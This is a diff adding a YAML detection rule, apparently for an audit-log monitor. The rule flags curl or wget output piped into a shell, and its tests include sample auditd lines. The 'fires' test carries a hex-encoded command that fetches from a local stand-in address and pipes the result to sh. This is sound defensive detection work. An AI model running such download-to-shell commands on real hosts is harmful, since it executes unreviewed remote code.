@@ -1,0 +1,24 @@
+id: download-piped-to-shell
+version: 1
+title: A download was sent straight into a shell
+description: >
+  A shell command gave the output of curl or wget to a shell. The host then
+  runs a program from the network that nobody could read first. Some
+  installers work this way, and so do attackers.
+severity: medium
+kind: match
+match:
+  class_uid: 1007
+  command_line:
+    regex: "(curl|wget)\\s[^|]*\\|\\s*(sudo\\s+)?(ba|da|z|k)?sh\\b"
+tests:
+  fires:
+    - name: the operator pipes a download into sh
+      collector: auditd
+      lines:
+        - 'node=jetson01 type=SYSCALL msg=audit(1797270419.622:230): arch=c00000b7 syscall=221 success=yes exit=0 a0=55ab4db7b0 a1=55ab4dec50 a2=55ab4d7eb0 a3=7f9c9df7a8 items=2 ppid=26164 pid=26182 auid=4294967295 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts1 ses=4294967295 comm="bash" exe="/bin/bash" key="ravnd_exec" UID="operator" EUID="operator" type=EXECVE msg=audit(1797270419.622:230): argc=3 a0="bash" a1="-c" a2=6375726C202D73202D6D203220687474703A2F2F3132372E302E302E313A392F78207C207368 type=CWD msg=audit(1797270419.622:230): cwd="/home/operator"'
+  silent:
+    - name: the operator downloads to a file
+      collector: auditd
+      lines:
+        - 'node=jetson01 type=SYSCALL msg=audit(1797270419.754:240): arch=c00000b7 syscall=221 success=yes exit=0 a0=55ab4e00d0 a1=55ab4dc450 a2=55ab4d7eb0 a3=7f9c9df7a8 items=2 ppid=26164 pid=26192 auid=4294967295 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts1 ses=4294967295 comm="curl" exe="/usr/bin/curl" key="ravnd_exec" UID="operator" EUID="operator" type=EXECVE msg=audit(1797270419.754:240): argc=7 a0="curl" a1="-s" a2="-m" a3="2" a4="http://127.0.0.1:9/x" a5="-o" a6="/tmp/ravnd-lab-tech/out" type=CWD msg=audit(1797270419.754:240): cwd="/home/operator"'
